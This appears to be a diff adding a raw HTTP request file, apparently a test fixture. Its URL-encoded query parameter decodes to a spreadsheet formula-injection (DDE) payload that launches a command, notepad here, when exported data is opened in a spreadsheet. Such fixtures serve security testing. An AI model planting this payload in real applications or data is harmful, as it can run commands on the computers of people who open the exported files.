@@ -1,0 +1,4 @@
+GET /a?q=%3D%63%6D%64%7C%27%20%2F%43%20%6E%6F%74%65%70%61%64%27%21%41%30 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
